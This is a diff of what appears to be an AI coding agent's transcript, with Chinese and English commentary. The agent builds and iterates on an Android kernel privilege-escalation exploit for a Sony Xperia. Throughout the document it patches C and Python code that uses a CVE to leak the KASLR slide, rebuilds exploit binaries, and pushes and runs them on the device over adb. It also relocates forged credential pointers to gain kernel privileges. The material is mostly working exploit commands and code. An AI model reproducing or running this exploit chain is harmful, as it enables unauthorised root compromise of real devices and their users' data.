-> - Ran ``{ diff -u src/core/common.h /tmp/ghostlock-main-src/src/core/common.h || true; diff -u src/core/util.c /tmp/ghostlock-main-src/src/core/util.c || true; diff -u src/core/main.c /tmp/ghostlock-main-src/src/core/main.c || true; } | sed 's#--- src/#--- a/src/#; s#+++ /tmp/ghostlock-main-src/src/#+++ b/src/#' > repro/xperia-first-success/v15-relocated-private-cred.patch; cat >> repro/xperia-first-success/README.md <<'EOF'
+> - Wrote `/tmp/lsprivilege-main-src/src/core/util.c` (+6 -4)
+> - Ran `make clean && make NDK_ROOT=$HOME/Library/Android/sdk/ndk/30.0.16248370 && cp lsprivilege /Users/nickji/Documents/Program/Analysis/lsprivilege-app/repro/xperia-first-success/lsprivilege-v15-relocated-private-cred && chmod 755 /Users/nickji/Documents/Program/Analysis/lsprivilege-app/repro/xperia-first-success/lsprivilege-v15-relocated-private-cred && shasum -a 256 lsprivilege`
+> - Ran ``{ diff -u src/core/common.h /tmp/lsprivilege-main-src/src/core/common.h || true; diff -u src/core/util.c /tmp/lsprivilege-main-src/src/core/util.c || true; diff -u src/core/main.c /tmp/lsprivilege-main-src/src/core/main.c || true; } | sed 's#--- src/#--- a/src/#; s#+++ /tmp/lsprivilege-main-src/src/#+++ b/src/#' > repro/xperia-first-success/v15-relocated-private-cred.patch; cat >> repro/xperia-first-success/README.md <<'EOF'
 >
 > V14 repaired the private cred before probing but still rebooted because the
 > four static pointers copied from the on-disk Image were pre-KASLR canonical
 > addresses. V15 converts those image VAs through `data_addr()` so the private
 > credential refers to valid direct-map aliases at runtime.
 > EOF
-> git add repro/xperia-first-success/README.md repro/xperia-first-success/ghostlock-v15-relocated-private-cred repro/xperia-first-success/v15-relocated-private-cred.patch && git commit -m 'Relocate Xperia private credential pointers'; adb wait-for-device; for i in $(seq 1 120); do b=$(adb shell getprop sys.boot_completed 2>/dev/null | tr -d '\r'); c=$(adb shell getprop sys.user.0.ce_available 2>/dev/null | tr -d '\r'); [ "$b" = 1 ] && [ "$c" = true ] && break; sleep 2; done; adb shell 'echo boot=$(getprop sys.boot_completed) ce=$(getprop sys.user.0.ce_available) uptime=$(cat /proc/uptime)'``
+> git add repro/xperia-first-success/README.md repro/xperia-first-success/lsprivilege-v15-relocated-private-cred repro/xperia-first-success/v15-relocated-private-cred.patch && git commit -m 'Relocate Xperia private credential pointers'; adb wait-for-device; for i in $(seq 1 120); do b=$(adb shell getprop sys.boot_completed 2>/dev/null | tr -d '\r'); c=$(adb shell getprop sys.user.0.ce_available 2>/dev/null | tr -d '\r'); [ "$b" = 1 ] && [ "$c" = true ] && break; sleep 2; done; adb shell 'echo boot=$(getprop sys.boot_completed) ce=$(getprop sys.user.0.ce_available) uptime=$(cat /proc/uptime)'``
 >
 > </details>
 >
@@ -4694,7 +4694,7 @@ V8 已保存并提交为 `e5f7990`，改用无反写副作用的 leaf-zero W1。
 >
 > <details><summary>Ran a command</summary>
 >
-> - Ran `sleep 5; adb shell 'run-as com.ghostlock.app sh -c "cat > files/ghostlock-v15-relocated-private-cred && chmod 700 files/ghostlock-v15-relocated-private-cred && rm -f files/.ghostlock_ksu.log"' < repro/xperia-first-success/ghostlock-v15-relocated-private-cred; adb shell 'logcat -b crash -c; echo uptime=$(cat /proc/uptime); service check activity; service check package'; set -o pipefail; adb shell "run-as com.ghostlock.app sh -c 'cd files && GHOSTLOCK_HOME=\$PWD TMPDIR=\$PWD HOME=\$PWD GHOSTLOCK_CORE=3 GHOSTLOCK_CONSUMER_CORE=4 ./ghostlock-v15-relocated-private-cred 2>&1'" | tee runlogs/xperia_v15_relocated_private_cred_try1.log`
+> - Ran `sleep 5; adb shell 'run-as org.lsposed.lsprivilege sh -c "cat > files/lsprivilege-v15-relocated-private-cred && chmod 700 files/lsprivilege-v15-relocated-private-cred && rm -f files/.lsprivilege_ksu.log"' < repro/xperia-first-success/lsprivilege-v15-relocated-private-cred; adb shell 'logcat -b crash -c; echo uptime=$(cat /proc/uptime); service check activity; service check package'; set -o pipefail; adb shell "run-as org.lsposed.lsprivilege sh -c 'cd files && LSPRIVILEGE_HOME=\$PWD TMPDIR=\$PWD HOME=\$PWD LSPRIVILEGE_CORE=3 LSPRIVILEGE_CONSUMER_CORE=4 ./lsprivilege-v15-relocated-private-cred 2>&1'" | tee runlogs/xperia_v15_relocated_private_cred_try1.log`
 >
 > </details>
 >
@@ -4706,12 +4706,12 @@ V8 已保存并提交为 `e5f7990`，改用无反写副作用的 leaf-zero W1。
 >
 > - Ran `adb wait-for-device && for i in $(seq 1 120); do b=$(adb shell getprop sys.boot_completed 2>/dev/null | tr -d '\r'); [ "$b" = 1 ] && break; sleep 2; done; adb shell 'echo boot=$(getprop sys.boot_completed) ce=$(getprop sys.user.0.ce_available) uptime=$(cat /proc/uptime); head -80 /sys/kernel/tracing/trace 2>/dev/null' | tee runlogs/xperia_v15_postboot_trace.txt`
 >
-> - Ran `rg -n "KASLR|kaslr|slide|nfulnl|logger|p0_" /tmp/ghostlock-main-src/src/core/{main.c,util.c,fops.c,target.h} | head -240; sed -n '80,180p' /tmp/ghostlock-main-src/src/core/main.c`
+> - Ran `rg -n "KASLR|kaslr|slide|nfulnl|logger|p0_" /tmp/lsprivilege-main-src/src/core/{main.c,util.c,fops.c,target.h} | head -240; sed -n '80,180p' /tmp/lsprivilege-main-src/src/core/main.c`
 >
 > <details><summary>Explored 2 files</summary>
 >
-> - Read `/tmp/ghostlock-main-src/src/core/fops.c`
-> - Read `/tmp/ghostlock-main-src/src/core/target.h`
+> - Read `/tmp/lsprivilege-main-src/src/core/fops.c`
+> - Read `/tmp/lsprivilege-main-src/src/core/target.h`
 >
 > </details>
 >
@@ -4725,10 +4725,10 @@ V8 已保存并提交为 `e5f7990`，改用无反写副作用的 leaf-zero W1。
 > - Ran `rg -n "fn named_struct" tools/extract_rs/src/btf.rs; git log -4 --oneline; adb get-state 2>/dev/null || true; adb shell 'echo boot=$(getprop sys.boot_completed) ce=$(getprop sys.user.0.ce_available) uptime=$(cat /proc/uptime)' 2>/dev/null || true`
 >
 > - Ran `cat > examples/cred_members.rs <<'EOF'
-> use std::path::Path; use ghostlock_extract::{boot::BootImage,btf::Btf};
+> use std::path::Path; use lsprivilege_extract::{boot::BootImage,btf::Btf};
 > fn main(){let b=BootImage::load(Path::new(&std::env::args().nth(1).unwrap())).unwrap();let (_,r)=b.embedded_btf_at().unwrap();let x=Btf::new(&r).unwrap();let t=x.named_struct("cred").unwrap();println!("size {}",t.size_or_type);for m in &t.members{println!("{:#x} {} type={}",m.bit_offset/8,m.name,m.type_id)}}
 > EOF
-> cargo run --release --example cred_members -- /Users/nickji/Downloads/A301SO_GhostLock_Analysis/a301so/67.2.A.3.178/kernel.Image; code=$?; rm examples/cred_members.rs; exit $code`
+> cargo run --release --example cred_members -- /Users/nickji/Downloads/A301SO_LSPrivilege_Analysis/a301so/67.2.A.3.178/kernel.Image; code=$?; rm examples/cred_members.rs; exit $code`
 >
 > </details>
 </details>
@@ -4750,7 +4750,7 @@ V8 已保存并提交为 `e5f7990`，改用无反写副作用的 leaf-zero W1。
 > <details><summary>Ran 2 commands</summary>
 >
 > - Ran `adb shell 'echo uptime=$(cat /proc/uptime) enforce=$(getenforce); service check activity; service check package; echo ---crash---; logcat -b crash -d -t 80 2>/dev/null; echo ---perms---; ls -l /proc/kallsyms /proc/modules /sys/kernel/tracing/trace /sys/kernel/tracing/trace_marker /sys/kernel/tracing/kprobe_events /sys/kernel/tracing/dynamic_events /sys/kernel/tracing/events/enable 2>/dev/null; echo ---sysctls---; cat /proc/sys/kernel/kptr_restrict /proc/sys/kernel/perf_event_paranoid 2>/dev/null; echo ---modules---; head -5 /proc/modules 2>/dev/null; echo ---kallsyms---; head -3 /proc/kallsyms 2>/dev/null'`
-> - Ran `adb shell 'id; find /sys/kernel/tracing -maxdepth 2 -type f -perm -002 -print 2>/dev/null | head -80; echo ---options---; ls -l /sys/kernel/tracing/options 2>/dev/null; echo ---available-tracers---; cat /sys/kernel/tracing/available_tracers 2>/dev/null; echo ---clock---; cat /sys/kernel/tracing/trace_clock 2>/dev/null; echo ghostlock-slide-probe > /sys/kernel/tracing/trace_marker; tail -5 /sys/kernel/tracing/trace'`
+> - Ran `adb shell 'id; find /sys/kernel/tracing -maxdepth 2 -type f -perm -002 -print 2>/dev/null | head -80; echo ---options---; ls -l /sys/kernel/tracing/options 2>/dev/null; echo ---available-tracers---; cat /sys/kernel/tracing/available_tracers 2>/dev/null; echo ---clock---; cat /sys/kernel/tracing/trace_clock 2>/dev/null; echo lsprivilege-slide-probe > /sys/kernel/tracing/trace_marker; tail -5 /sys/kernel/tracing/trace'`
 >
 > </details>
 >
@@ -4768,7 +4768,7 @@ V8 已保存并提交为 `e5f7990`，改用无反写副作用的 leaf-zero W1。
 >
 > - Ran `git show 0f7b867:src/core/slide.c | sed -n '260,620p'; git show 0f7b867:src/core/main.c | rg -n "slide|stext|kbase" -C 10`
 >
-> - Ran `for s in log_slide_child_context p0_alias_image_offset sched_setattr_tid fdset_put_word fdset_get_word kaslr_base kaslr_slide kaslr_done; do echo ===$s===; rg -n "${s}" /tmp/ghostlock-main-src/src/core || true; done`
+> - Ran `for s in log_slide_child_context p0_alias_image_offset sched_setattr_tid fdset_put_word fdset_get_word kaslr_base kaslr_slide kaslr_done; do echo ===$s===; rg -n "${s}" /tmp/lsprivilege-main-src/src/core || true; done`
 >
 > <details><summary>Explored a search</summary>
 >
@@ -4780,22 +4780,22 @@ V8 已保存并提交为 `e5f7990`，改用无反写副作用的 leaf-zero W1。
 >
 > </details>
 >
-> 历史中找到了完整的 `slide.c`：它利用同一 CVE 把 `loggers[0]` 中的运行时 `nfulnl_logger` 指针复制进可读的 `boot_id`，再减去静态偏移得到 canonical `_text`。我正在把它作为独立 `GHOSTLOCK_SLIDE_ONLY` 诊断阶段接回当前 5.15 分支；先只泄漏 slide，不执行 W1/W2。
+> 历史中找到了完整的 `slide.c`：它利用同一 CVE 把 `loggers[0]` 中的运行时 `nfulnl_logger` 指针复制进可读的 `boot_id`，再减去静态偏移得到 canonical `_text`。我正在把它作为独立 `LSPRIVILEGE_SLIDE_ONLY` 诊断阶段接回当前 5.15 分支；先只泄漏 slide，不执行 W1/W2。
 >
 > <details><summary>Ran 2 commands</summary>
 >
-> - Ran `git show 0f7b867:src/core/slide.c > /tmp/ghostlock-main-src/src/core/slide.c; python3 - <<'PY'
-    > p='/tmp/ghostlock-main-src/src/core/slide.c'
+> - Ran `git show 0f7b867:src/core/slide.c > /tmp/lsprivilege-main-src/src/core/slide.c; python3 - <<'PY'
+    > p='/tmp/lsprivilege-main-src/src/core/slide.c'
     > s=open(p).read()
     > s=s.replace('    page_base = prepare_good_kernel_page(PAGE_PAYLOAD_SLIDE);','    page_base = prepare_good_kernel_page();')
     > s=s.replace('      log_slide_child_context();\n','')
     > s=s.replace('  uint64_t off = p0_alias_image_offset(SLIDE_NFULNL_LOGGER);','  uint64_t off = SLIDE_NFULNL_LOGGER_OFF;')
     > open(p,'w').write(s)
-    > p='/tmp/ghostlock-main-src/Makefile'
+    > p='/tmp/lsprivilege-main-src/Makefile'
     > s=open(p).read().replace('  src/core/util.c \\\n  src/core/fops.c','  src/core/util.c \\\n  src/core/slide.c \\\n  src/core/fops.c')
     > open(p,'w').write(s)
     > PY
-    > cat >> /tmp/ghostlock-main-src/src/core/common.h <<'EOF'
+    > cat >> /tmp/lsprivilege-main-src/src/core/common.h <<'EOF'
 >
 > /* Optional pre-exploit canonical KASLR slide diagnostic. */
 > extern uint64_t kaslr_base;
@@ -4804,20 +4804,20 @@ V8 已保存并提交为 `e5f7990`，改用无反写副作用的 leaf-zero W1。
 > int slide_leak_kernel_base(void);
 > EOF
 > python3 - <<'PY'
-> p='/tmp/ghostlock-main-src/src/core/slide.c'
+> p='/tmp/lsprivilege-main-src/src/core/slide.c'
 > s=open(p).read()
 > s=s.replace('#define SLIDE_MAX_ATTEMPTS 20','#define SLIDE_MAX_ATTEMPTS 3\n\nuint64_t kaslr_base;\nuint64_t kaslr_slide;\nint kaslr_done;')
 > open(p,'w').write(s)
-> p='/tmp/ghostlock-main-src/src/core/main.c'
+> p='/tmp/lsprivilege-main-src/src/core/main.c'
 > s=open(p).read()
 > needle='  TIMER("exploit start");\n'
-> repl=needle+'\n  if (getenv("GHOSTLOCK_SLIDE_ONLY")) {\n    pr_info("5.15 canonical slide diagnostic\n");\n    int ok = slide_leak_kernel_base();\n    return ok ? 0 : 1;\n  }\n'
+> repl=needle+'\n  if (getenv("LSPRIVILEGE_SLIDE_ONLY")) {\n    pr_info("5.15 canonical slide diagnostic\n");\n    int ok = slide_leak_kernel_base();\n    return ok ? 0 : 1;\n  }\n'
 > assert needle in s
 > s=s.replace(needle,repl,1)
 > open(p,'w').write(s)
 > PY
 > make clean && make NDK_ROOT=$HOME/Library/Android/sdk/ndk/30.0.16248370`
-> - Ran `git -C /Users/nickji/Documents/Program/Analysis/ghostlock-app show 0f7b867:src/core/slide.c > src/core/slide.c; python3 - <<'PY'
+> - Ran `git -C /Users/nickji/Documents/Program/Analysis/lsprivilege-app show 0f7b867:src/core/slide.c > src/core/slide.c; python3 - <<'PY'
 > p='src/core/slide.c'; s=open(p).read(); s=s.replace('#define SLIDE_MAX_ATTEMPTS 20','#define SLIDE_MAX_ATTEMPTS 3\n\nuint64_t kaslr_base;\nuint64_t kaslr_slide;\nint kaslr_done;'); s=s.replace('    page_base = prepare_good_kernel_page(PAGE_PAYLOAD_SLIDE);','    page_base = prepare_good_kernel_page();'); s=s.replace('      log_slide_child_context();\n',''); s=s.replace('  uint64_t off = p0_alias_image_offset(SLIDE_NFULNL_LOGGER);','  uint64_t off = SLIDE_NFULNL_LOGGER_OFF;'); open(p,'w').write(s)
 > p='src/core/main.c'; s=open(p).read(); s=s.replace('pr_info("5.15 canonical slide diagnostic\n");','pr_info("5.15 canonical slide diagnostic\\n");'); open(p,'w').write(s)
 > PY
@@ -4831,9 +4831,9 @@ V8 已保存并提交为 `e5f7990`，改用无反写副作用的 leaf-zero W1。
 >
 > <details><summary>Explored a search, ran 3 commands</summary>
 >
-> - Ran `cp /tmp/ghostlock-main-src/ghostlock repro/xperia-first-success/ghostlock-v16-slide-probe && chmod 755 repro/xperia-first-success/ghostlock-v16-slide-probe; shasum -a 256 repro/xperia-first-success/ghostlock-v16-slide-probe; adb shell 'run-as com.ghostlock.app sh -c "cat > files/ghostlock-v16-slide-probe && chmod 700 files/ghostlock-v16-slide-probe"' < repro/xperia-first-success/ghostlock-v16-slide-probe; adb shell 'echo uptime=$(cat /proc/uptime); service check activity; service check package'; set -o pipefail; adb shell "run-as com.ghostlock.app sh -c 'cd files && GHOSTLOCK_HOME=\$PWD TMPDIR=\$PWD HOME=\$PWD GHOSTLOCK_CORE=3 GHOSTLOCK_CONSUMER_CORE=4 GHOSTLOCK_SLIDE_ONLY=1 ./ghostlock-v16-slide-probe 2>&1'" | tee runlogs/xperia_v16_slide_probe_try1.log`
+> - Ran `cp /tmp/lsprivilege-main-src/lsprivilege repro/xperia-first-success/lsprivilege-v16-slide-probe && chmod 755 repro/xperia-first-success/lsprivilege-v16-slide-probe; shasum -a 256 repro/xperia-first-success/lsprivilege-v16-slide-probe; adb shell 'run-as org.lsposed.lsprivilege sh -c "cat > files/lsprivilege-v16-slide-probe && chmod 700 files/lsprivilege-v16-slide-probe"' < repro/xperia-first-success/lsprivilege-v16-slide-probe; adb shell 'echo uptime=$(cat /proc/uptime); service check activity; service check package'; set -o pipefail; adb shell "run-as org.lsposed.lsprivilege sh -c 'cd files && LSPRIVILEGE_HOME=\$PWD TMPDIR=\$PWD HOME=\$PWD LSPRIVILEGE_CORE=3 LSPRIVILEGE_CONSUMER_CORE=4 LSPRIVILEGE_SLIDE_ONLY=1 ./lsprivilege-v16-slide-probe 2>&1'" | tee runlogs/xperia_v16_slide_probe_try1.log`
 >
-> - Ran `rg -n "PSELECT_ENTER_DELAY_USEC|SLIDE_PSELECT|SLIDE_WAIT" /tmp/ghostlock-main-src/src/core/{target.h,slide.c}; git show 0f7b867:src/devices/findn5/offsets.h | rg -n "SLIDE|PSELECT" -C 2; adb shell 'echo uptime=$(cat /proc/uptime) enforce=$(getenforce); service check activity; service check package'`
+> - Ran `rg -n "PSELECT_ENTER_DELAY_USEC|SLIDE_PSELECT|SLIDE_WAIT" /tmp/lsprivilege-main-src/src/core/{target.h,slide.c}; git show 0f7b867:src/devices/findn5/offsets.h | rg -n "SLIDE|PSELECT" -C 2; adb shell 'echo uptime=$(cat /proc/uptime) enforce=$(getenforce); service check activity; service check package'`
 >
 > <details><summary>Explored a search</summary>
 >
@@ -4841,7 +4841,7 @@ V8 已保存并提交为 `e5f7990`，改用无反写副作用的 leaf-zero W1。
 >
 > </details>
 >
-> - Ran `git show 0f7b867:src/core/target.h | rg -n "SLIDE_PSELECT|PSELECT" -C 1; sed -n '80,100p' /tmp/ghostlock-main-src/src/core/common.h`
+> - Ran `git show 0f7b867:src/core/target.h | rg -n "SLIDE_PSELECT|PSELECT" -C 1; sed -n '80,100p' /tmp/lsprivilege-main-src/src/core/common.h`
 >
 > </details>
 >
@@ -4849,8 +4849,8 @@ V8 已保存并提交为 `e5f7990`，改用无反写副作用的 leaf-zero W1。
 >
 > <details><summary>Edited a file, ran a command</summary>
 >
-> - Wrote `/tmp/ghostlock-main-src/src/core/slide.c` (+1 -1)
-> - Ran `make clean && make NDK_ROOT=$HOME/Library/Android/sdk/ndk/30.0.16248370 && cp ghostlock /Users/nickji/Documents/Program/Analysis/ghostlock-app/repro/xperia-first-success/ghostlock-v16-slide-probe && shasum -a 256 ghostlock; adb shell 'run-as com.ghostlock.app sh -c "cat > files/ghostlock-v16-slide-probe && chmod 700 files/ghostlock-v16-slide-probe"' < /Users/nickji/Documents/Program/Analysis/ghostlock-app/repro/xperia-first-success/ghostlock-v16-slide-probe`
+> - Wrote `/tmp/lsprivilege-main-src/src/core/slide.c` (+1 -1)
+> - Ran `make clean && make NDK_ROOT=$HOME/Library/Android/sdk/ndk/30.0.16248370 && cp lsprivilege /Users/nickji/Documents/Program/Analysis/lsprivilege-app/repro/xperia-first-success/lsprivilege-v16-slide-probe && shasum -a 256 lsprivilege; adb shell 'run-as org.lsposed.lsprivilege sh -c "cat > files/lsprivilege-v16-slide-probe && chmod 700 files/lsprivilege-v16-slide-probe"' < /Users/nickji/Documents/Program/Analysis/lsprivilege-app/repro/xperia-first-success/lsprivilege-v16-slide-probe`
 >
 > </details>
 >
@@ -4858,8 +4858,8 @@ V8 已保存并提交为 `e5f7990`，改用无反写副作用的 leaf-zero W1。
 >
 > <details><summary>Edited a file, ran a command</summary>
 >
-> - Ran `set -o pipefail; adb shell "run-as com.ghostlock.app sh -c 'cd files && GHOSTLOCK_HOME=\$PWD TMPDIR=\$PWD HOME=\$PWD GHOSTLOCK_CORE=3 GHOSTLOCK_CONSUMER_CORE=4 GHOSTLOCK_SLIDE_ONLY=1 ./ghostlock-v16-slide-probe 2>&1'" | tee runlogs/xperia_v16_slide_probe_try2.log`
-> - Wrote `/tmp/ghostlock-main-src/src/core/slide.c` (+3 -3)
+> - Ran `set -o pipefail; adb shell "run-as org.lsposed.lsprivilege sh -c 'cd files && LSPRIVILEGE_HOME=\$PWD TMPDIR=\$PWD HOME=\$PWD LSPRIVILEGE_CORE=3 LSPRIVILEGE_CONSUMER_CORE=4 LSPRIVILEGE_SLIDE_ONLY=1 ./lsprivilege-v16-slide-probe 2>&1'" | tee runlogs/xperia_v16_slide_probe_try2.log`
+> - Wrote `/tmp/lsprivilege-main-src/src/core/slide.c` (+3 -3)
 >
 > </details>
 >
@@ -4867,15 +4867,15 @@ V8 已保存并提交为 `e5f7990`，改用无反写副作用的 leaf-zero W1。
 >
 > <details><summary>Explored a file, ran 3 commands</summary>
 >
-> - Ran `make clean && make NDK_ROOT=$HOME/Library/Android/sdk/ndk/30.0.16248370 >/tmp/v16-build.log && cp ghostlock /Users/nickji/Documents/Program/Analysis/ghostlock-app/repro/xperia-first-success/ghostlock-v16-slide-probe; adb shell 'run-as com.ghostlock.app sh -c "cat > files/ghostlock-v16-slide-probe && chmod 700 files/ghostlock-v16-slide-probe"' < /Users/nickji/Documents/Program/Analysis/ghostlock-app/repro/xperia-first-success/ghostlock-v16-slide-probe; set -o pipefail; adb shell "run-as com.ghostlock.app sh -c 'cd files && GHOSTLOCK_HOME=\$PWD TMPDIR=\$PWD HOME=\$PWD GHOSTLOCK_CORE=3 GHOSTLOCK_CONSUMER_CORE=4 GHOSTLOCK_SLIDE_ONLY=1 ./ghostlock-v16-slide-probe 2>&1'" | tee runlogs/xperia_v16_slide_probe_shift_m2.log`
+> - Ran `make clean && make NDK_ROOT=$HOME/Library/Android/sdk/ndk/30.0.16248370 >/tmp/v16-build.log && cp lsprivilege /Users/nickji/Documents/Program/Analysis/lsprivilege-app/repro/xperia-first-success/lsprivilege-v16-slide-probe; adb shell 'run-as org.lsposed.lsprivilege sh -c "cat > files/lsprivilege-v16-slide-probe && chmod 700 files/lsprivilege-v16-slide-probe"' < /Users/nickji/Documents/Program/Analysis/lsprivilege-app/repro/xperia-first-success/lsprivilege-v16-slide-probe; set -o pipefail; adb shell "run-as org.lsposed.lsprivilege sh -c 'cd files && LSPRIVILEGE_HOME=\$PWD TMPDIR=\$PWD HOME=\$PWD LSPRIVILEGE_CORE=3 LSPRIVILEGE_CONSUMER_CORE=4 LSPRIVILEGE_SLIDE_ONLY=1 ./lsprivilege-v16-slide-probe 2>&1'" | tee runlogs/xperia_v16_slide_probe_shift_m2.log`
 >
-> - Ran `adb shell 'run-as com.ghostlock.app sh -c "pkill -9 ghostlock-v16-slide-probe 2>/dev/null || true; cat > files/ghostlock-v16-slide-m2 && chmod 700 files/ghostlock-v16-slide-m2"' < repro/xperia-first-success/ghostlock-v16-slide-probe; adb shell 'run-as com.ghostlock.app ls -l files/ghostlock-v16-slide-m2; echo uptime=$(cat /proc/uptime); service check activity; service check package'; set -o pipefail; adb shell "run-as com.ghostlock.app sh -c 'cd files && GHOSTLOCK_HOME=\$PWD TMPDIR=\$PWD HOME=\$PWD GHOSTLOCK_CORE=3 GHOSTLOCK_CONSUMER_CORE=4 GHOSTLOCK_SLIDE_ONLY=1 ./ghostlock-v16-slide-m2 2>&1'" | tee runlogs/xperia_v16_slide_probe_shift_m2.log`
+> - Ran `adb shell 'run-as org.lsposed.lsprivilege sh -c "pkill -9 lsprivilege-v16-slide-probe 2>/dev/null || true; cat > files/lsprivilege-v16-slide-m2 && chmod 700 files/lsprivilege-v16-slide-m2"' < repro/xperia-first-success/lsprivilege-v16-slide-probe; adb shell 'run-as org.lsposed.lsprivilege ls -l files/lsprivilege-v16-slide-m2; echo uptime=$(cat /proc/uptime); service check activity; service check package'; set -o pipefail; adb shell "run-as org.lsposed.lsprivilege sh -c 'cd files && LSPRIVILEGE_HOME=\$PWD TMPDIR=\$PWD HOME=\$PWD LSPRIVILEGE_CORE=3 LSPRIVILEGE_CONSUMER_CORE=4 LSPRIVILEGE_SLIDE_ONLY=1 ./lsprivilege-v16-slide-m2 2>&1'" | tee runlogs/xperia_v16_slide_probe_shift_m2.log`
 >
-> - Ran `sed -n '430,500p' /tmp/ghostlock-main-src/src/core/fops.c; git show 0f7b867:src/core/slide.c | sed -n '35,115p'`
+> - Ran `sed -n '430,500p' /tmp/lsprivilege-main-src/src/core/fops.c; git show 0f7b867:src/core/slide.c | sed -n '35,115p'`
 >
 > <details><summary>Explored a file</summary>
 >
-> - Read `/tmp/ghostlock-main-src/src/core/fops.c`
+> - Read `/tmp/lsprivilege-main-src/src/core/fops.c`
 >
 > </details>
 >
@@ -4885,8 +4885,8 @@ V8 已保存并提交为 `e5f7990`，改用无反写副作用的 leaf-zero W1。
 >
 > <details><summary>Edited a file, ran a command</summary>
 >
-> - Wrote `/tmp/ghostlock-main-src/src/core/slide.c` (+8 -10)
-> - Ran `make clean >/dev/null && make NDK_ROOT=$HOME/Library/Android/sdk/ndk/30.0.16248370 >/tmp/v16-build.log && cp ghostlock /Users/nickji/Documents/Program/Analysis/ghostlock-app/repro/xperia-first-success/ghostlock-v16-slide-probe; adb shell 'run-as com.ghostlock.app sh -c "cat > files/ghostlock-v16-slide-compact && chmod 700 files/ghostlock-v16-slide-compact"' < /Users/nickji/Documents/Program/Analysis/ghostlock-app/repro/xperia-first-success/ghostlock-v16-slide-probe; set -o pipefail; adb shell "run-as com.ghostlock.app sh -c 'cd files && GHOSTLOCK_HOME=\$PWD TMPDIR=\$PWD HOME=\$PWD GHOSTLOCK_CORE=3 GHOSTLOCK_CONSUMER_CORE=4 GHOSTLOCK_SLIDE_ONLY=1 ./ghostlock-v16-slide-compact 2>&1'" | tee runlogs/xperia_v16_slide_probe_compact.log`
+> - Wrote `/tmp/lsprivilege-main-src/src/core/slide.c` (+8 -10)
+> - Ran `make clean >/dev/null && make NDK_ROOT=$HOME/Library/Android/sdk/ndk/30.0.16248370 >/tmp/v16-build.log && cp lsprivilege /Users/nickji/Documents/Program/Analysis/lsprivilege-app/repro/xperia-first-success/lsprivilege-v16-slide-probe; adb shell 'run-as org.lsposed.lsprivilege sh -c "cat > files/lsprivilege-v16-slide-compact && chmod 700 files/lsprivilege-v16-slide-compact"' < /Users/nickji/Documents/Program/Analysis/lsprivilege-app/repro/xperia-first-success/lsprivilege-v16-slide-probe; set -o pipefail; adb shell "run-as org.lsposed.lsprivilege sh -c 'cd files && LSPRIVILEGE_HOME=\$PWD TMPDIR=\$PWD HOME=\$PWD LSPRIVILEGE_CORE=3 LSPRIVILEGE_CONSUMER_CORE=4 LSPRIVILEGE_SLIDE_ONLY=1 ./lsprivilege-v16-slide-compact 2>&1'" | tee runlogs/xperia_v16_slide_probe_compact.log`
 >
 > </details>
 >
@@ -4896,30 +4896,30 @@ V8 已保存并提交为 `e5f7990`，改用无反写副作用的 leaf-zero W1。
 >
 > <details><summary>Edited 3 files, explored a file, ran 4 commands</summary>
 >
-> - Ran `tail -20 /tmp/ghostlock-main-src/src/core/common.h; sed -n '1084,1102p' /tmp/ghostlock-main-src/src/core/main.c; sed -n '1,18p' /tmp/ghostlock-main-src/Makefile`
+> - Ran `tail -20 /tmp/lsprivilege-main-src/src/core/common.h; sed -n '1084,1102p' /tmp/lsprivilege-main-src/src/core/main.c; sed -n '1,18p' /tmp/lsprivilege-main-src/Makefile`
 >
 > <details><summary>Explored a file</summary>
 >
-> - Read `/tmp/ghostlock-main-src/Makefile`
+> - Read `/tmp/lsprivilege-main-src/Makefile`
 >
 > </details>
 >
 > - Ran `python3 - <<'PY'
 > from pathlib import Path
-> p=Path('/tmp/ghostlock-main-src/Makefile'); s=p.read_text().replace('  src/core/slide.c \\\n',''); p.write_text(s)
-> p=Path('/tmp/ghostlock-main-src/src/core/common.h'); s=p.read_text(); marker='\n/* Optional pre-exploit canonical KASLR slide diagnostic. */\n'; s=s.split(marker)[0]+'\n'; p.write_text(s)
-> p=Path('/tmp/ghostlock-main-src/src/core/main.c'); s=p.read_text(); start=s.index('\n  if (getenv("GHOSTLOCK_SLIDE_ONLY")) {'); end=s.index('\n  if (getenv("GHOSTLOCK_515_PHASE1_PROBE"))',start); s=s[:start]+s[end:]; p.write_text(s)
-> Path('/tmp/ghostlock-main-src/src/core/slide.c').unlink(missing_ok=True)
+> p=Path('/tmp/lsprivilege-main-src/Makefile'); s=p.read_text().replace('  src/core/slide.c \\\n',''); p.write_text(s)
+> p=Path('/tmp/lsprivilege-main-src/src/core/common.h'); s=p.read_text(); marker='\n/* Optional pre-exploit canonical KASLR slide diagnostic. */\n'; s=s.split(marker)[0]+'\n'; p.write_text(s)
+> p=Path('/tmp/lsprivilege-main-src/src/core/main.c'); s=p.read_text(); start=s.index('\n  if (getenv("LSPRIVILEGE_SLIDE_ONLY")) {'); end=s.index('\n  if (getenv("LSPRIVILEGE_515_PHASE1_PROBE"))',start); s=s[:start]+s[end:]; p.write_text(s)
+> Path('/tmp/lsprivilege-main-src/src/core/slide.c').unlink(missing_ok=True)
 > PY`
 >
-> - Wrote `/tmp/ghostlock-main-src/src/core/common.h` (+3 -1)
-> - Wrote `/tmp/ghostlock-main-src/src/core/util.c` (+49 -4)
+> - Wrote `/tmp/lsprivilege-main-src/src/core/common.h` (+3 -1)
+> - Wrote `/tmp/lsprivilege-main-src/src/core/util.c` (+49 -4)
 >
-> - Wrote `/tmp/ghostlock-main-src/src/core/main.c` (+25 -13)
+> - Wrote `/tmp/lsprivilege-main-src/src/core/main.c` (+25 -13)
 >
-> - Ran `make clean && make NDK_ROOT=$HOME/Library/Android/sdk/ndk/30.0.16248370 && cp ghostlock /Users/nickji/Documents/Program/Analysis/ghostlock-app/repro/xperia-first-success/ghostlock-v17-prebuilt-initcred-repair && chmod 755 /Users/nickji/Documents/Program/Analysis/ghostlock-app/repro/xperia-first-success/ghostlock-v17-prebuilt-initcred-repair && shasum -a 256 ghostlock`
+> - Ran `make clean && make NDK_ROOT=$HOME/Library/Android/sdk/ndk/30.0.16248370 && cp lsprivilege /Users/nickji/Documents/Program/Analysis/lsprivilege-app/repro/xperia-first-success/lsprivilege-v17-prebuilt-initcred-repair && chmod 755 /Users/nickji/Documents/Program/Analysis/lsprivilege-app/repro/xperia-first-success/lsprivilege-v17-prebuilt-initcred-repair && shasum -a 256 lsprivilege`
 >
